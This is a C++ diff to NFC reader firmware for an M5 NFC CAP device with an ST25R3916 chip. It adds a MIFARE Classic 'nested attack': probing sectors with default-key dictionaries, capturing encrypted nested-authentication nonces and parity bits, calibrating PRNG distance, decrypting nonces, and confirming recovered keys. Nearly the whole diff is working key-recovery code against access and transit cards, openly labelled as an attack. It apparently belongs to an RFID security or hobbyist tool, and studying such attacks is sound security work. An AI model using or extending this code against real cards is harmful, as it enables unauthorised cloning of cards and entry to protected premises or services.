@@ -3866,7 +3866,8 @@ public:
                                 uint8_t block,
                                 const std::array<uint8_t, 6> &key,
                                 const std::vector<uint8_t> &uid,
-                                Crypto1Local &crypto)
+                                Crypto1Local &crypto,
+                                uint32_t *nt0_out = nullptr)
     {
         auto &hexlog = NfcHexLog::get();
         char auth_label[32];
@@ -3888,6 +3889,7 @@ public:
         uint8_t tail4[4] = {uid[uid.size() - 4], uid[uid.size() - 3], uid[uid.size() - 2], uid[uid.size() - 1]};
         const uint32_t u32 = array_to32(tail4);
         const uint32_t nt = array_to32(rb);
+        if (nt0_out) *nt0_out = nt;  // plaintext first-auth nonce (nested-attack PRNG anchor)
 
         static thread_local std::mt19937 rng(static_cast<uint32_t>(
             std::chrono::steady_clock::now().time_since_epoch().count()));
@@ -4022,6 +4024,329 @@ public:
         std::copy(rx, rx + 16, out.begin());
         return true;
     }
+
+    // ───────────────────────────────────────────────────────────────────────
+    //  Nested crypto1 nonce collection (M5 NFC CAP acting as a reader).
+    //
+    //  The realistic single-device equivalent of MFKey64: given one key the
+    //  card already accepts (e.g. a factory key on sector 0), recover the keys
+    //  of other sectors without a PN532Killer and without sniffing a genuine
+    //  reader. After authenticating to the known sector, the reader issues a
+    //  *nested* AUTH to the target sector; the card answers with its nonce
+    //  ENCRYPTED under the target-sector cipher (nt_enc = nt ^ ks(uid^nt)) plus
+    //  the per-byte parity bits. Those feed the `nested` solver, which — knowing
+    //  the plaintext nonce is prng_successor(anchor, d) for d near a calibrated
+    //  hint — recovers the target key.
+    //
+    //  Hardware/timing caveat (same class of caveat as the crypto1 dump and the
+    //  MFKey32v2 sniffer): the PRNG advance anchor→target is calibrated against
+    //  the known sector and absorbed by a search window, but real host-timing
+    //  jitter on the CAP has not been measured on-device here.
+    // ───────────────────────────────────────────────────────────────────────
+
+    // One captured nested authentication.
+    struct NestedNonce {
+        uint32_t anchor = 0;  // plaintext nonce of the known-key auth that set the PRNG timeline
+        uint32_t nt_enc = 0;  // encrypted target-sector nonce, big-endian word, as received
+        uint8_t  parity = 0;  // 4 wire parity bits, bit i = nonce byte i (byte 0 = MSB)
+        bool     valid  = false;
+    };
+
+    struct NestedCollection {
+        uint32_t uid = 0;       // 4-byte UID word used in authentication
+        NestedNonce a;          // first nonce (anchor A)
+        NestedNonce b;          // second nonce (distinct anchor B)
+        int d_hint = 0;         // calibrated PRNG distance anchor→target
+        int window = 12;        // ± search window around d_hint
+        bool static_nonce = false;  // card with a fixed (non-PRNG) nonce
+        bool valid = false;
+    };
+
+    // PRNG distance a→b: smallest d with prng_successor_local(a,d)==b over one
+    // LFSR period, or -1 if unrelated (static-nonce / non-weak card).
+    static int nonce_distance_local(uint32_t a, uint32_t b)
+    {
+        uint32_t x = a;
+        for (int d = 0; d < 0xFFFF; ++d) {
+            if (x == b) return d;
+            x = prng_successor_local(x, 1U);
+        }
+        return -1;
+    }
+
+    // Stream-decrypt a nested nonce captured from a sector whose key we KNOW:
+    // recover nt from nt_enc = nt ^ ks(known_key, uid^nt). Keystream bit i
+    // depends only on uid^nt bits already decrypted, so we decrypt bit by bit.
+    static uint32_t decrypt_nested_nonce(uint64_t known_key, uint32_t uid, uint32_t nt_enc)
+    {
+        Crypto1Local c;
+        c.init(known_key);
+        uint32_t nt = 0;
+        for (int i = 0; i < 32; ++i) {
+            const int wb = i ^ 24;  // big-endian bit position within the word
+            const uint8_t ks = c.parity_keystream_bit();              // filter() before stepping
+            const uint8_t ct = static_cast<uint8_t>((nt_enc >> wb) & 1U);
+            const uint8_t pt = static_cast<uint8_t>(ks ^ ct);         // decrypted nonce bit
+            nt |= static_cast<uint32_t>(pt) << wb;
+            const uint8_t uid_bit = static_cast<uint8_t>((uid >> wb) & 1U);
+            c.step_with((uid_bit ^ pt) != 0, false);                  // feed uid^nt (plaintext fb)
+        }
+        return nt;
+    }
+
+#if defined(__linux__)
+    // Issue an encrypted nested AUTH(auth_cmd, block) over the current
+    // (already-authenticated) session cipher and capture the tag's 4-byte nonce
+    // response exactly as transmitted (encrypted) plus its 4 parity bits.
+    bool st25r_mfc_nested_nonce(Crypto1Local &session, uint8_t auth_cmd, uint8_t block,
+                                uint32_t &nt_enc_out, uint8_t &par_out)
+    {
+        const uint8_t cmd[2] = {auth_cmd, block};
+        // Nested AUTH command is sent encrypted WITH CRC-A (send_encrypted appends
+        // it); the card answers with a 4-byte nonce, no CRC.
+        if (!st25r_set_aux_crc_mode(true)) return false;
+        if (!st25r_mfc_send_encrypted(session, cmd, sizeof(cmd))) return false;
+
+        constexpr uint16_t nonce_bits = 4U * 9U;                      // 4 bytes, byte+parity each
+        constexpr uint8_t  nonce_enc_len = static_cast<uint8_t>((nonce_bits + 7U) >> 3);  // 5
+
+        uint8_t encoded[8] = {0};
+        St25rIrqStatus first_irq;
+        St25rIrqStatus last_irq;
+        uint16_t fifo_cnt = 0;
+        if (!st25r_wait_for_nfca_rx(first_irq, last_irq, 50)) {
+            if (!st25r_wait_fifo_after_missed_rxe(fifo_cnt)) return false;
+        } else {
+            if (!st25r_read_fifo_count(fifo_cnt)) return false;
+        }
+        if (fifo_cnt < nonce_enc_len) return false;
+        if (!st25r_fifo_read(encoded, nonce_enc_len)) return false;
+        if (fifo_cnt > nonce_enc_len) {
+            uint8_t sink[16] = {0};
+            uint16_t rem = static_cast<uint16_t>(fifo_cnt - nonce_enc_len);
+            while (rem > 0) {
+                const uint8_t n = static_cast<uint8_t>(std::min<uint16_t>(rem, sizeof(sink)));
+                st25r_fifo_read(sink, n);
+                rem = static_cast<uint16_t>(rem - n);
+            }
+        }
+
+        uint8_t nbytes[4] = {0};
+        uint8_t npar[4] = {0};
+        uint16_t nlen = 0;
+        if (!decode_st25r3916_parity_frame(encoded, nonce_bits, nbytes, npar, sizeof(nbytes), nlen) ||
+            nlen != 4) {
+            return false;
+        }
+
+        nt_enc_out = array_to32(nbytes);
+        uint8_t p = 0;
+        for (int i = 0; i < 4; ++i) p |= static_cast<uint8_t>((npar[i] & 1U) << i);
+        par_out = p;
+        return true;
+    }
+
+    // Collect two nested nonces for cracking `target_block`'s key, using
+    // `known_block` + `known_key` (known_cmd = 0x60/0x61) as the anchor sector.
+    // target_cmd selects key A (0x60) or key B (0x61) of the target sector.
+    bool nested_collect(uint8_t known_block, const std::array<uint8_t, 6> &known_key, uint8_t known_cmd,
+                        uint8_t target_block, uint8_t target_cmd,
+                        NestedCollection &out, std::string *error)
+    {
+        if (fd_ < 0) { if (error) *error = "SPI device not open"; return false; }
+
+        std::vector<uint8_t> uid0;
+        uint8_t sak0 = 0;
+        if (!st25r_nfca_select_uid(uid0, sak0) || uid0.size() < 4) {
+            if (error) *error = "nested: card select failed";
+            set_rf_field(false);
+            return false;
+        }
+        const std::string selected_uid = hex_compact(uid0.data(), uid0.size());
+        const uint8_t tail4[4] = {uid0[uid0.size() - 4], uid0[uid0.size() - 3],
+                                  uid0[uid0.size() - 2], uid0[uid0.size() - 1]};
+        out.uid = array_to32(tail4);
+        const uint64_t kknown = key_to64(known_key);
+
+        auto reselect_auth = [&](Crypto1Local &crypto, uint32_t *nt0) -> bool {
+            std::vector<uint8_t> su;
+            uint8_t ss = 0;
+            if (!st25r_nfca_select_uid(su, ss)) return false;
+            if (hex_compact(su.data(), su.size()) != selected_uid) return false;
+            return st25r_mfc_authenticate(known_cmd, known_block, known_key, su, crypto, nt0);
+        };
+
+        // Calibration: auth(known) → nested-auth(known, decryptable). Same frame
+        // lengths as the target rounds, so the PRNG advance matches.
+        Crypto1Local cal;
+        uint32_t nt0_cal = 0;
+        if (!reselect_auth(cal, &nt0_cal)) {
+            if (error) *error = "nested: known-key auth failed (calibration)";
+            set_rf_field(false);
+            return false;
+        }
+        uint32_t enc_cal = 0;
+        uint8_t par_cal = 0;
+        if (!st25r_mfc_nested_nonce(cal, known_cmd, known_block, enc_cal, par_cal)) {
+            if (error) *error = "nested: calibration nonce capture failed";
+            set_rf_field(false);
+            return false;
+        }
+        const uint32_t nt_cal = decrypt_nested_nonce(kknown, out.uid, enc_cal);
+        const int d_cal = nonce_distance_local(nt0_cal, nt_cal);
+        out.static_nonce = (d_cal < 0);
+        out.d_hint = out.static_nonce ? 0 : d_cal;
+        out.window = out.static_nonce ? 0 : 12;
+
+        // Two target rounds with distinct anchors (first-auth plaintext nonces).
+        auto one_round = [&](NestedNonce &slot) -> bool {
+            Crypto1Local crypto;
+            uint32_t anchor = 0;
+            if (!reselect_auth(crypto, &anchor)) return false;
+            uint32_t enc = 0;
+            uint8_t par = 0;
+            if (!st25r_mfc_nested_nonce(crypto, target_cmd, target_block, enc, par)) return false;
+            slot.anchor = anchor;
+            slot.nt_enc = enc;
+            slot.parity = par;
+            slot.valid = true;
+            return true;
+        };
+
+        if (!one_round(out.a)) {
+            if (error) *error = "nested: target nonce A capture failed";
+            set_rf_field(false);
+            return false;
+        }
+        if (!one_round(out.b)) {
+            if (error) *error = "nested: target nonce B capture failed";
+            set_rf_field(false);
+            return false;
+        }
+
+        set_rf_field(false);
+
+        // For a static-nonce card every nonce is the same constant (nt_cal, the
+        // decrypted known-sector nonce), so both anchors are that plaintext and
+        // the solver runs at d=0 (nt = prng_successor(anchor, 0) = anchor).
+        if (out.static_nonce) {
+            out.a.anchor = nt_cal;
+            out.b.anchor = nt_cal;
+        }
+        out.valid = out.a.valid && out.b.valid;
+        return out.valid;
+    }
+
+    // Per-sector key knowledge for a nested attack plan.
+    struct NestedTargetSector {
+        int sector = 0;
+        int trailer_block = 0;
+        bool key_a_known = false;
+        bool key_b_known = false;
+        std::array<uint8_t, 6> key_a{};
+        std::array<uint8_t, 6> key_b{};
+    };
+
+    struct NestedPlan {
+        bool valid = false;
+        uint32_t uid = 0;
+        uint8_t sak = 0;
+        int sector_count = 0;
+        int known_block = 0;                 // trailer block of an authenticable sector
+        std::array<uint8_t, 6> known_key{};  // a key the card already accepts
+        uint8_t known_cmd = 0x60;            // 0x60 key A / 0x61 key B for known_block
+        std::vector<NestedTargetSector> sectors;
+    };
+
+    // Probe the dictionary across every sector to build a nested-attack plan:
+    // which sectors' keys are already known (the anchor candidates) and which
+    // remain to be recovered. Needs at least one known key to anchor from.
+    bool nested_prepare(const std::vector<std::string> *key_hex_list,
+                        const std::string &tag_hint,
+                        NestedPlan &plan,
+                        std::string *error)
+    {
+        if (fd_ < 0) { if (error) *error = "SPI device not open"; return false; }
+
+        std::vector<uint8_t> uid;
+        uint8_t sak = 0;
+        if (!st25r_nfca_select_uid(uid, sak) || uid.size() < 4) {
+            if (error) *error = "nested: card select failed";
+            set_rf_field(false);
+            return false;
+        }
+        const std::string selected_uid = hex_compact(uid.data(), uid.size());
+        const uint8_t tail4[4] = {uid[uid.size() - 4], uid[uid.size() - 3],
+                                  uid[uid.size() - 2], uid[uid.size() - 1]};
+        plan.uid = array_to32(tail4);
+        plan.sak = sak;
+        plan.sector_count = mfc_sector_count_from_sak_tag(sak, tag_hint);
+
+        std::vector<std::array<uint8_t, 6>> auth_keys = mfc_default_keys();
+        append_external_mfc_keys(auth_keys, key_hex_list);
+
+        auto try_auth = [&](uint8_t cmd, int trailer, const std::array<uint8_t, 6> &k) -> bool {
+            std::vector<uint8_t> su;
+            uint8_t ss = 0;
+            if (!st25r_nfca_select_uid(su, ss)) return false;
+            if (hex_compact(su.data(), su.size()) != selected_uid) return false;
+            Crypto1Local c;
+            return st25r_mfc_authenticate(cmd, static_cast<uint8_t>(trailer), k, su, c);
+        };
+
+        bool have_anchor = false;
+        plan.sectors.resize(static_cast<size_t>(plan.sector_count));
+        for (int s = 0; s < plan.sector_count; ++s) {
+            NestedTargetSector &ts = plan.sectors[static_cast<size_t>(s)];
+            ts.sector = s;
+            ts.trailer_block = mfc_sector_trailer_block(s);
+            for (const auto &k : auth_keys) {
+                if (!ts.key_a_known && try_auth(0x60, ts.trailer_block, k)) {
+                    ts.key_a_known = true;
+                    ts.key_a = k;
+                    if (!have_anchor) {
+                        have_anchor = true;
+                        plan.known_block = ts.trailer_block;
+                        plan.known_key = k;
+                        plan.known_cmd = 0x60;
+                    }
+                }
+                if (!ts.key_b_known && try_auth(0x61, ts.trailer_block, k)) {
+                    ts.key_b_known = true;
+                    ts.key_b = k;
+                    if (!have_anchor) {
+                        have_anchor = true;
+                        plan.known_block = ts.trailer_block;
+                        plan.known_key = k;
+                        plan.known_cmd = 0x61;
+                    }
+                }
+                if (ts.key_a_known && ts.key_b_known) break;
+            }
+        }
+
+        set_rf_field(false);
+        if (!have_anchor) {
+            if (error) *error = "nested: no known key to anchor from (dictionary exhausted)";
+            return false;
+        }
+        plan.valid = true;
+        return true;
+    }
+
+    // Confirm a candidate key by a real authentication to `block`.
+    bool mfc_try_key(int block, const std::array<uint8_t, 6> &key, uint8_t auth_cmd)
+    {
+        if (fd_ < 0) return false;
+        std::vector<uint8_t> su;
+        uint8_t ss = 0;
+        if (!st25r_nfca_select_uid(su, ss)) { set_rf_field(false); return false; }
+        Crypto1Local c;
+        const bool ok = st25r_mfc_authenticate(auth_cmd, static_cast<uint8_t>(block), key, su, c);
+        set_rf_field(false);
+        return ok;
+    }
+#endif  // __linux__
 
     // Key-authenticated MIFARE Classic dump over the SPI ST25R3916 (software
     // crypto1). Probes each sector with the default + user key dictionary, then
